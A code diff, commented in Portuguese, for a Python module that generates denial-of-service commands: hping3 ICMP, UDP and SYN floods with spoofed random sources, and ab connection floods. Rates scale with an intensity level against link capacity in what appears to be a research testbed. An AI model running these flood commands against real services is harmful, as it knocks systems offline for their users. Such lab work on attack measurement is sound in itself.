@@ -1,7 +1,10 @@
 """Comandos de ataque do v2: a intensidade ι escala a taxa pedida.
 
 ι é relativa à capacidade do gargalo do caminho do atacante até o serviço:
-  * volumétricos (ICMP, UDP): taxa de bits = ι × capacidade, convertida em pps;
+  * volumétricos (ICMP, UDP): taxa = ι × k × capacidade, com
+    k = 0.9 / max(IOTA_LEVELS) = 0.225, de modo que ι=4 ocupa 90% da
+    capacidade (ι=0.5→11%, ι=1→22%, ι=2→45%, ι=4→90%), preservando os
+    quatro níveis distintos e mantendo a janela mensurável;
   * SYN: ι × 500 pps (o SYN flood não limita banda; escala a pressão de estado);
   * TCP / HTTP / POST / STRESS: ι × nº de conexões base do v1 (200/100/100/200).
 Com vários alvos a taxa total é dividida entre eles. A taxa PEDIDA é gravada no
@@ -14,11 +17,12 @@ import sys
 
 ATTACK_TYPES = ("ICMP", "SYN", "TCP", "UDP", "HTTP", "POST", "STRESS")
 IOTA_LEVELS = (0.5, 1.0, 2.0, 4.0)
-MAX_PPS = 20000             # teto total de pacotes/s por atacante (subido de 8000)
+VOLUMETRIC_MAX_FRACTION = 0.9    # ι=4 ocupa 90% da capacidade do gargalo
+MAX_PPS = 20000                  # teto total de pacotes/s por atacante
 VOLUMETRIC_BYTES = 1400
-SYN_BASE_PPS = 2000         # subido de 500: mais pressão de estado no SYN
+SYN_BASE_PPS = 2000              # mais pressão de estado no SYN
 BASE_CONNECTIONS = {"TCP": 200, "HTTP": 100, "POST": 100, "STRESS": 200}
-MAX_CONNECTIONS = 1000      # subido de 800; exige `ulimit -n 4096` no shell do ataque
+MAX_CONNECTIONS = 1000           # exige `ulimit -n 4096` no shell do ataque
 
 
 def requested(kind, iota, capacity_mbps, victims=1):
@@ -28,9 +32,8 @@ def requested(kind, iota, capacity_mbps, victims=1):
         raise ValueError(f"Tipos suportados: {', '.join(ATTACK_TYPES)}")
     victims = max(1, victims)
     if kind in ("ICMP", "UDP"):
-        pps = iota * capacity_mbps * 1e6 / (8 * VOLUMETRIC_BYTES)
-        pps = min(pps, 0.8 * capacity_mbps * 1e6 / (8 * VOLUMETRIC_BYTES))  # capa em 80% da capacidade
-        pps = min(pps, 0.8 * capacity_mbps * 1e6 / (8 * VOLUMETRIC_BYTES))  # capa em 80% da capacidade: deixa banda para o trafego legitimo
+        scale = VOLUMETRIC_MAX_FRACTION / max(IOTA_LEVELS)  # 0.9 / 4 = 0.225
+        pps = iota * scale * capacity_mbps * 1e6 / (8 * VOLUMETRIC_BYTES)
         return {"pps": max(20.0, min(pps, MAX_PPS) / victims)}
     if kind == "SYN":
         return {"pps": max(20.0, min(iota * SYN_BASE_PPS, MAX_PPS) / victims)}
@@ -43,26 +46,25 @@ def command(kind, vip, iota, capacity_mbps, victims, tools, body=None):
     kind = kind.upper()
     rate = requested(kind, iota, capacity_mbps, victims)
 
-    # ICMP: troca ping por hping3 --icmp --flood (sem -i, manda o mais rápido possível).
-    # Se precisar manter taxa controlada para o smoke_v2 (delivered/requested),
-    # use: ["hping3", "--icmp", "-d", str(VOLUMETRIC_BYTES),
-    #       "-i", f"u{int(1e6 / rate['pps'])}", vip]
+    # ICMP: hping3 com taxa controlada (-i), respeitando ι × k × capacidade.
     if kind == "ICMP":
-        return ["hping3", "--icmp", "-d", str(VOLUMETRIC_BYTES), "-i", f"u{int(1e6 / rate['pps'])}", vip]
+        return ["hping3", "--icmp", "-d", str(VOLUMETRIC_BYTES),
+                "-i", f"u{int(1e6 / rate['pps'])}", vip]
 
-    # SYN: --flood + --rand-source (falsifica origem, dificulta bloqueio).
-    # Para manter taxa controlada: troque "--flood" por "-i", f"u{int(1e6 / rate['pps'])}".
+    # SYN: taxa controlada (-i) + --rand-source. Mantém pressão de estado
+    # sem inundar o link (SYN é de estado, não volumétrico).
     if kind == "SYN":
-        return ["hping3", "-S", "--flood", "--rand-source", "-p", "80", vip]
+        return ["hping3", "-S", "--rand-source", "-p", "80",
+                "-i", f"u{int(1e6 / rate['pps'])}", vip]
 
-    # UDP: --flood no lugar de -i controlado.
+    # UDP: hping3 com taxa controlada (-i), respeitando ι × k × capacidade.
     if kind == "UDP":
-        return ["hping3", "--udp", "-p", "80", "-d", str(VOLUMETRIC_BYTES), "-i", f"u{int(1e6 / rate['pps'])}", vip]
+        return ["hping3", "--udp", "-p", "80", "-d", str(VOLUMETRIC_BYTES),
+                "-i", f"u{int(1e6 / rate['pps'])}", vip]
 
     n = str(rate["connections"])
 
-    # TCP: troca conn_flood.py (threading Python, limitado pelo GIL) por ab em C
-    # com concorrência n. Se quiser manter conn_flood.py, reverta esta linha.
+    # TCP: ab em C com concorrência n (mais forte que conn_flood.py em Python).
     if kind == "TCP":
         return ["ab", "-q", "-n", "1000000", "-c", n, f"http://{vip}/"]
 
